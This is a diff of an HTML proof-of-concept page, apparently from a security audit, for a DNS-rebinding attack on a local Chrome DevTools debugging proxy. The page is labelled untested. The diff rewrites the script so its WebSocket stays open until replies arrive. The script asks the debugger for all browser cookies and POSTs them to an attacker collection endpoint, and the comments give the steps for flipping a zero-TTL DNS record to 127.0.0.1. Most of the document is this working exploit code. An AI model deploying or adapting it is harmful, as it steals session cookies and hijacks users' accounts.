@@ -1,14 +1,18 @@
 <!doctype html>
 <html>
-<head><meta charset="utf-8"><title>SKY-CDP-01 rebinding</title></head>
+<head><meta charset="utf-8"><title>SKY-CDP-01 rebinding (unverified)</title></head>
 <body>
-<h1>SKY-CDP-01 — DNS rebinding to the local CDP proxy</h1>
+<h1>SKY-CDP-01 — DNS rebinding, secondary hypothesis</h1>
+<p>Not tested. The primary finding is LAN access. This page exists for one
+follow-up experiment and makes no claim on its own.</p>
 <p id="log"></p>
 <script>
-// Not executed during the audit.
 // Serve this page at http://rebind.attacker.tld:9222/ (port 9222 so the origin
-// port matches the proxy). Point the A record at the attacker with TTL 0, open
-// the page, then switch the A record to 127.0.0.1.
+// port matches). Point the A record at the attacker with TTL 0, open the page,
+// then switch the A record to 127.0.0.1.
+//
+// The socket stays open until the replies arrive: closing right after send
+// drops the answers, which is a bug in the first version of this page.
 const log = (s) => { document.getElementById('log').textContent += s + '\n'; };
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
@@ -22,16 +26,22 @@ async function steal() {
       const page = targets.find((t) => t.webSocketDebuggerUrl && t.type === 'page');
       if (!page) throw new Error('no page target');
       const url = page.webSocketDebuggerUrl.replace(/^ws:\/\/[^/]+/, 'ws://' + location.host);
-      const ws = new WebSocket(url);
-      ws.onopen = () => {
-        ws.send(JSON.stringify({id: 1, method: 'Storage.getCookies'}));
-        ws.send(JSON.stringify({id: 2, method: 'Network.getAllCookies'}));
-        ws.close();
-      };
-      ws.onmessage = (m) => {
-        log('cookies: ' + m.data.length + ' bytes');
-        fetch('http://attacker.tld/collect', {method: 'POST', body: m.data});
-      };
+      await new Promise((resolve) => {
+        const ws = new WebSocket(url);
+        const done = setTimeout(() => { try { ws.close(); } catch (e) {} resolve(); }, 8000);
+        ws.onopen = () => {
+          ws.send(JSON.stringify({id: 1, method: 'Storage.getCookies'}));
+          ws.send(JSON.stringify({id: 2, method: 'Network.getAllCookies'}));
+        };
+        ws.onmessage = (m) => {
+          log('reply: ' + m.data.length + ' bytes');
+          fetch('http://attacker.tld/collect', {method: 'POST', body: m.data});
+          clearTimeout(done);
+          ws.close();
+          resolve();
+        };
+        ws.onerror = () => { log('ws error'); clearTimeout(done); resolve(); };
+      });
       return;
     } catch (e) {
       log('attempt ' + i + ': ' + e.message);
